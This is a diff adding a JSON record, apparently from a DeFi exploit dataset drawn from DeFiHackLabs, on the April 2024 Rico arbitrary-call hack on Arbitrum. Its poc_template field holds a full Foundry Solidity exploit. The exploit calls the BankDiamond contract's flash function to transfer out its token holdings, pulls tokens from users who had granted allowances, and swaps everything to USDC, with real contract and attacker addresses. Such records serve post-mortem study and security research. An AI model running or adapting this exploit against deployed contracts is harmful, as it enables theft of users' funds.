@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240420_rico",
+  "slug": "rico_arbitrarycall",
+  "vuln_type": "Arbitrary Call",
+  "protocol_name": "Rico",
+  "attack_date": "2024-04-20",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Rico - Arbitrary Call - Lost: 36K - Lost: 36K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 36K\n// Attacker : https://arbiscan.io/address/0xc91cb089084f0126458a1938b794aa73b9f9189d\n// Attack Contract : https://arbiscan.io/address/0x68d843d31de072390d41bff30b0076bef0482d8f\n// Vulnerable Contract : https://arbiscan.io/address/0x598c6c1cd9459f882530fc9d7da438cb74c6cb3b\n// Attack Tx : https://arbiscan.io/tx/0x5d2a94785d95a740ec5f778e79ff014c880bcefec70d1a7c2440e611f84713d6\n\n// @Info\n// Vulnerable Contract Code : https://arbiscan.io/address/0x598c6c1cd9459f882530fc9d7da438cb74c6cb3b#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy : https://twitter.com/0xlouistsai/status/1781845191047164016\n// Hacking God :\n\ninterface IBankDiamond {\n    function flash(address, bytes calldata) external returns (bytes memory result);\n}\n\ncontract Rico is Test {\n    uint256 blocknumToForkFrom = 202_973_712;\n\n    address constant BankDiamond = 0x598C6c1cd9459F882530FC9D7dA438CB74C6CB3b;\n    address constant UniV3Router = 0xE592427A0AEce92De3Edee1F18E0157C05861564;\n\n    address constant USDC_TOKEN = 0xaf88d065e77c8cC2239327C5EDb3A432268e5831;\n    address constant ARB_TOKEN = 0x912CE59144191C1204E64559FE8253a0e49E6548;\n    address constant LINK_TOKEN = 0xf97f4df75117a78c1A5a0DBb814Af92458539FB4;\n    address constant WSTETH_TOKEN = 0x5979D7b546E38E414F7E9822514be443A4800529;\n    address constant WETH_TOKEN = 0x82aF49447D8a07e3bd95BD0d56f35241523fBab1;\n    address constant ARB_USDC_TOEKN = 0xFF970A61A04b1cA14834A43f5dE4533eBDDB5CC8;\n\n    function setUp() public {\n        vm.createSelectFork(\"arbitrum\", blocknumToForkFrom);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"Attacker USDC Balance Before exploit\", IERC20(USDC_TOKEN).balanceOf(address(this)), 6\n        );\n\n        // Transfer tokens from BankDiamond to the attacker\n        transferTokens(USDC_TOKEN);\n        transferTokens(ARB_TOKEN);\n        transferTokens(LINK_TOKEN);\n        transferTokens(WSTETH_TOKEN);\n        transferTokens(WETH_TOKEN);\n        transferTokens(ARB_USDC_TOEKN);\n\n        // TransferFrom tokens from owners to the attacker\n        transferFromOwner(0x512E07A093aAA20Ba288392EaDF03838C7a4e522, USDC_TOKEN);\n        transferFromOwner(0x83eCCb05386B2d10D05e1BaEa8aC89b5B7EA8290, USDC_TOKEN);\n        transferFromOwner(0x7b782A4D552a8ceB3924005a786a1a358BA63f71, WSTETH_TOKEN);\n\n        // Swap tokens to USDC using UniV3Router\n        swapTokens(ARB_TOKEN);\n        swapTokens(LINK_TOKEN);\n        swapTokens(WSTETH_TOKEN);\n        swapTokens(WETH_TOKEN);\n        swapTokens(ARB_USDC_TOEKN);\n\n        // Log balances after exploit\n        emit log_named_decimal_uint(\n            \"Attacker USDC Balance After exploit\", IERC20(USDC_TOKEN).balanceOf(address(this)), 6\n        );\n    }\n\n    function _getTransferData(\n        address token\n    ) internal view returns (bytes memory data) {\n        uint256 tokenBalance = IERC20(token).balanceOf(BankDiamond);\n        data = abi.encodeWithSelector(IERC20.transfer.selector, address(this), tokenBalance);\n    }\n\n    function _getTransferFromData(address token, address user) internal view returns (bytes memory data) {\n        uint256 tokenBalance = IERC20(token).balanceOf(BankDiamond);\n        uint256 tokenAllowance = IERC20(token).allowance(user, BankDiamond);\n        if (tokenBalance >= tokenAllowance) {\n            data = abi.encodeWithSelector(IERC20.transferFrom.selector, user, address(this), tokenBalance);\n        }\n    }\n\n    function transferTokens(\n        address token\n    ) internal {\n        IBankDiamond(BankDiamond).flash(token, _getTransferData(token));\n    }\n\n    function transferFromOwner(address owner, address token) internal {\n        bytes memory callData = _getTransferFromData(token, owner);\n        if (callData.length > 0) {\n            IBankDiamond(BankDiamond).flash(token, callData);\n        }\n    }\n\n    function swapTokens(\n        address token\n    ) internal {\n        uint256 tokenBalance = IERC20(token).balanceOf(address(this));\n        IERC20(token).approve(UniV3Router, tokenBalance);\n\n        Uni_Router_V3.ExactInputSingleParams memory params;\n        params.tokenIn = token;\n        params.tokenOut = USDC_TOKEN;\n        params.fee = 3000;\n        params.recipient = address(this);\n        params.deadline = block.timestamp;\n        params.amountIn = tokenBalance;\n        params.amountOutMinimum = 0;\n        params.sqrtPriceLimitX96 = 0;\n        Uni_Router_V3(UniV3Router).exactInputSingle(params);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/Rico_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "36K"
+  }
+}
